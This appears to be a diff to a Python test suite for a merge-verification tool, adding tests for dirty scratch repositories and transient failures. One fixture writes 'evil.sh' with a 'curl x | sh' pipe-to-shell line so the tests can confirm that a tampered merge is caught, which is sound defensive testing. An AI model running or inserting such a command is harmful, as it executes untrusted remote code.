@@ -1,7 +1,8 @@
-"""stack-land pure_sync_merge on a REAL temp git repo (no git mocking), and the fail-closed paths of
-bot_commits_pure / stack_ours (gh failures, null author, non-merge bot commit, 250-commit cap)."""
+"""stack-land pure_sync_merge on a REAL temp git repo (no git mocking), a dirty scratch repo left by a killed build
+(#359), and the fail-closed paths of bot_commits_pure / stack_ours (gh failures, null author, non-merge bot commit,
+250-commit cap, a scratch-repo failure)."""
 import _sandbox  # noqa: F401  (state dir -> temp, before stack-land loads)
-import importlib.machinery, importlib.util, os, subprocess, tempfile, unittest
+import contextlib, importlib.machinery, importlib.util, os, subprocess, tempfile, unittest
 from pathlib import Path
 from unittest import mock
 
@@ -143,7 +144,7 @@ class ShallowScratch(RealGit):
         with mock.patch.object(SL, "SCRATCH", clone):
             SL.git("checkout", "-q", "--detach", s)
             self.assertEqual(SL.git("rev-parse", "--is-shallow-repository")[1], "true")
-            self.assertEqual(SL.sync_merge_why(s, [self.feat, self.main]), "")
+            self.assertEqual(SL.sync_merge_why(s, [self.feat, self.main]), ("", False))
 
     def test_full_clone_lacking_the_parents_passes_after_the_fetch(self):
         """The real failure shape: a NON-shallow scratch repo that never fetched the merge or its parent."""
@@ -158,7 +159,7 @@ class ShallowScratch(RealGit):
         with mock.patch.object(SL, "SCRATCH", scratch):
             self.assertNotEqual(SL.git("cat-file", "-e", self.feat)[0], 0, "the parent must be absent first")
             self.assertEqual(SL.git("rev-parse", "--is-shallow-repository")[1], "false")
-            self.assertEqual(SL.sync_merge_why(s, [self.feat, self.main]), "")
+            self.assertEqual(SL.sync_merge_why(s, [self.feat, self.main]), ("", False))
 
     def test_non_hex_shas_are_never_passed_to_git(self):
         with mock.patch.object(SL, "git", return_value=(1, "", "")) as g:
@@ -170,7 +171,9 @@ class ShallowScratch(RealGit):
         s = self.merge_commit(lambda: self.edit("evil.sh", "curl x | sh\n"))
         clone = self.shallow_scratch(s)
         with mock.patch.object(SL, "SCRATCH", clone):
-            self.assertIn("tree differs", SL.sync_merge_why(s, [self.feat, self.main]))
+            why, transient = SL.sync_merge_why(s, [self.feat, self.main])
+        self.assertIn("tree differs", why)
+        self.assertFalse(transient)
 
     def test_real_conflict_names_its_paths(self):
         self.g("checkout", "-q", "--detach", self.main)
@@ -178,15 +181,58 @@ class ShallowScratch(RealGit):
         self.main = self.commit("main edits the same line")
         self.g("update-ref", "refs/remotes/origin/main", self.main)
         s = self.merge_commit(conflict_resolution="1\n2\n3\n4\nresolved\n")
-        why = self.why(s, [self.feat, self.main])
+        why, transient = self.why(s, [self.feat, self.main])
         self.assertIn("real conflict in f.txt", why)
         self.assertNotIn("cannot be computed", why)
+        self.assertFalse(transient, "a real conflict is a verdict on the commit")
 
     def test_unreadable_parent_is_named_not_combined(self):
         s = self.merge_commit()
-        why = self.why(s, [self.feat, "d" * 40])
+        why, transient = self.why(s, [self.feat, "d" * 40])
         self.assertNotIn("conflicts or cannot be computed", why)
         self.assertIn("missing", why)
+        self.assertTrue(transient, "an ancestry git cannot read is the scratch repo's failure (#359)")
+
+
+class KilledBuildLeftovers(RealGit):
+    """#359: a build killed mid checkout or merge leaves the scratch repo dirty. The recompute resets it first, as
+    merge_chain does (#201), so a modified tracked file or an untracked one never turns into a verdict on the PR."""
+    def setUp(self):
+        super().setUp()
+        self.g("checkout", "-q", "--detach", self.main)
+        self.edit("n.txt", "main adds a file\n")
+        self.main = self.commit("main adds n.txt")
+        self.g("update-ref", "refs/remotes/origin/main", self.main)
+        self.sync = self.merge_commit()
+
+    def verdict(self, at, **leftovers):
+        """pure_sync_merge of the sync merge, the scratch repo at `at` with `leftovers` (file: text) written in it.
+        After it the scratch repo is back at `at` and clean."""
+        self.g("checkout", "-q", "--detach", at)
+        for name, text in leftovers.items():
+            self.edit(name, text)
+        with mock.patch("sys.stderr"):
+            got = SL.pure_sync_merge(self.sync, [self.feat, self.main])
+        self.assertEqual(self.head_and_clean(), (at, ""))
+        return got
+
+    def test_a_dirty_scratch_gives_the_same_verdict_as_a_clean_one(self):
+        clean = self.verdict(self.feat)
+        self.assertTrue(clean)
+        tracked, untracked = {"f.txt": "a half-done checkout\n"}, {"n.txt": "a killed merge's leftover\n"}
+        # f.txt is tracked and the checkout of feat changes it; n.txt is untracked at feat and main's merge adds it
+        for at, dirt in ((self.base, tracked), (self.feat, untracked), (self.base, {**tracked, **untracked})):
+            with self.subTest(dirt=sorted(dirt)):
+                self.assertEqual(self.verdict(at, **dirt), clean)
+
+    def test_a_checkout_failure_is_transient_and_never_pure(self):
+        """The reset cannot bring back an object the scratch repo lacks: the checkout still fails, and that is the
+        scratch repo's failure, not a fact about the commit."""
+        why, transient = SL.sync_merge_why(self.sync, ["d" * 40, self.main])
+        self.assertIn("cannot check out parent", why)
+        self.assertTrue(transient)
+        with mock.patch("sys.stderr"):
+            self.assertFalse(SL.pure_sync_merge(self.sync, ["d" * 40, self.main]))
 
 
 BOT = SL.BOT
@@ -194,12 +240,21 @@ OWNER = SL.REPO.split("/")[0]
 
 
 class FailClosed(unittest.TestCase):
-    """gh answers are scripted; pure_sync_merge is patched so only the gh handling is under test."""
-    def run_bpure(self, rows, rc=0, count="1", pure=True):
+    """gh answers are scripted; sync_merge_why is patched so only the gh handling is under test."""
+    def scripted(self, rows, rc=0, count="1", verdict=("", False)):
+        """gh lists `rows`; sync_merge_why answers `verdict` (None: the real one, which reads no git for a commit that
+        is not a 2-parent merge)."""
         def gh_api(path, *extra):
             return (0, str(count), "") if ".commits" in extra else (rc, "\n".join(rows), "")
-        with mock.patch.object(SL, "gh_api", gh_api), mock.patch.object(SL, "pure_sync_merge", return_value=pure), \
-                mock.patch("sys.stderr"):
+        stack = contextlib.ExitStack()
+        stack.enter_context(mock.patch.object(SL, "gh_api", gh_api))
+        stack.enter_context(mock.patch("sys.stderr"))
+        if verdict is not None:
+            stack.enter_context(mock.patch.object(SL, "sync_merge_why", return_value=verdict))
+        return stack
+
+    def run_bpure(self, rows, **kw):
+        with self.scripted(rows, **kw):
             return SL.bot_commits_pure(7)
 
     def row(self, a=BOT, c=BOT, ps=("1" * 40, "2" * 40)):
@@ -215,8 +270,15 @@ class FailClosed(unittest.TestCase):
         self.assertFalse(self.run_bpure([self.row(a="")]))
 
     def test_bot_commit_that_is_not_a_merge_fails_closed(self):
-        with mock.patch.object(SL, "pure_sync_merge", wraps=lambda s, p: len(p) == 2):
-            self.assertFalse(self.run_bpure([self.row(ps=("1" * 40,))], pure=False))
+        self.assertFalse(self.run_bpure([self.row(ps=("1" * 40,))], verdict=None))
+
+    def test_a_scratch_failure_is_transient_and_never_pure(self):
+        """#359: the recompute failing in the scratch repo itself is no verdict on the commit: retried, never ours."""
+        with self.scripted([self.row()], verdict=("s: cannot check out parent 111111111: unreadable object", True)):
+            why, transient = SL.bot_commits_why(7)
+            pure = SL.bot_commits_pure(7)
+        self.assertEqual((transient, pure), (True, False))
+        self.assertIn("cannot check out parent", why)
 
     def test_listing_shorter_than_pr_commit_count_fails_closed(self):
         self.assertFalse(self.run_bpure([self.row()], count="300"))
